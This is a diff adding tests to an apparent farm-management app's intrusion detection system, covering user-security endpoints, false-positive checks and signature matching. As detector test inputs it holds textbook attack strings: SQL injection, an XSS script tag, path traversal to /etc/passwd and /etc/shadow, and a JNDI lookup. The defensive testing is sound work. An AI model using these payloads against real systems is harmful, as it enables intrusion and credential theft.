@@ -313,3 +313,64 @@ def test_dataset_label_mapping_and_loader(tmp_path):
     out = list(labels.load_csv(f, "cicids2017"))
     assert [l for _, l in out] == ["normal", "port_scan"] and out[1][0] == {"Flow Duration": 20.0}
     assert set(labels.SEVERITY) >= set(labels.LABELS)
+
+
+async def test_user_security_endpoints(app, client, creds, helpers, sa_h):
+    users = (await client.get("/security/users", headers=sa_h)).json()
+    assert users["total"] >= 3 and "password_hash" not in json.dumps(users) and {u["role"] for u in users["items"]} >= {"farmer", "admin", "super_admin"}
+    adm = next(u for u in users["items"] if u["role"] == "admin")
+    farmer = next(u for u in users["items"] if u["role"] == "farmer")
+    assert (await client.post(f"/security/users/{farmer['id']}/disable", headers=sa_h)).json() == {"detail": "only_admin_accounts"}
+    assert (await client.post(f"/security/users/{adm['id']}/disable", headers=sa_h)).status_code == 204
+    assert (await client.post("/auth/login", json={"email": creds.admin[0], "password": creds.admin[1]})).status_code in (401, 403)
+    assert (await client.post(f"/security/users/{adm['id']}/enable", headers=sa_h)).status_code == 204
+    assert (await client.post("/auth/login", json={"email": creds.admin[0], "password": creds.admin[1]})).status_code == 200
+    la = (await client.get("/security/login-attempts?success=false", headers=sa_h)).json()
+    assert set(la) == {"total", "items"} and all(not a["success"] for a in la["items"])
+    assert (await client.get("/security/audit-logs?q=disable", headers=sa_h)).json()["total"] >= 1
+
+
+def _route_samples():
+    import re
+    routes = json.loads((Path(__file__).resolve().parents[2] / "ml" / "ids" / "routes.json").read_text())
+    for method, tpl in routes:
+        path = re.sub(r"\{[^}]+\}", "3f2a9c1e-5b7d-4e8a-9c3d-1a2b3c4d5e6f", tpl)
+        for q in (None, "limit=25&offset=0", "role=super_admin", "status=open&severity=high", "q=login", "success=false", "trust_status=pending", "purpose=ids_flow"):
+            yield method, path, q if method == "GET" else None
+
+
+async def test_every_legitimate_endpoint_passes_model_and_signatures(eng):
+    from app.ids import signatures
+    flagged = []
+    for method, path, q in _route_samples():
+        label, conf, _ = eng.http.predict(method, path, q, None)
+        if (label != "normal" and conf >= 0.85) or signatures.match(normalize(method, path, q, None)):
+            flagged.append((method, path, q, label, round(conf, 2)))
+    assert not flagged, flagged[:5]   # a legitimate dashboard/app request must never look like an attack
+
+
+def test_signatures_catch_textbook_payloads_and_spare_hard_negatives():
+    from app.ids import signatures
+    n = lambda *a: normalize(*a)  # noqa: E731
+    assert signatures.match(n("GET", "/x", "q=%27%20or%20%271%27%3D%271", None)) == "sql_injection"
+    assert signatures.match(n("POST", "/x", None, '{"a": "<script>alert(1)</script>"}')) == "xss"
+    assert signatures.match(n("GET", "/api/v1/../../etc/passwd", None, None)) == "suspicious_api"
+    assert signatures.match(n("GET", "/x", "q=${jndi:ldap://e.test/a}", None)) == "suspicious_api"
+    for ok in ({"name": "O'Brien farm"}, {"name": "مزرعة النور"}, {"note": "select a crop, drop-in visit, union of farmers, or maybe tomorrow, test--1"}, {"name": "Farmer's field"}):
+        assert signatures.match(n("POST", "/api/v1/farms", None, json.dumps(ok))) is None, ok
+
+
+async def test_automatic_verdicts_never_log_out_privileged_users(app, eng, client, creds, helpers, sa_h):
+    from app.models.identity import Session as UserSession
+    probe = "/crops?file=../../../etc/shadow"
+    c = from_ip(app, "203.0.113.31")
+    await c.get(probe, headers=sa_h)                       # super_admin: opens a case, keeps the session
+    await eng.drain()
+    assert (await client.get("/security/cases", headers=sa_h)).status_code == 200
+    d = (await rows(app, IdsDetection, IdsDetection.label == "suspicious_api"))[0]
+    assert d.detector in ("signature", "http_model")
+    assert not [a for a in await rows(app, ResponseAction) if a.action == "revoke_sessions"]
+    farmer = helpers.auth(await helpers.login(client, creds.farmer))
+    await from_ip(app, "203.0.113.32").get("/crops?file=../../../etc/passwd", headers=farmer)
+    farmer_acts = [a for a in await rows(app, ResponseAction) if a.action == "revoke_sessions"]
+    assert len(farmer_acts) == 1                           # farmers' sessions are revoked
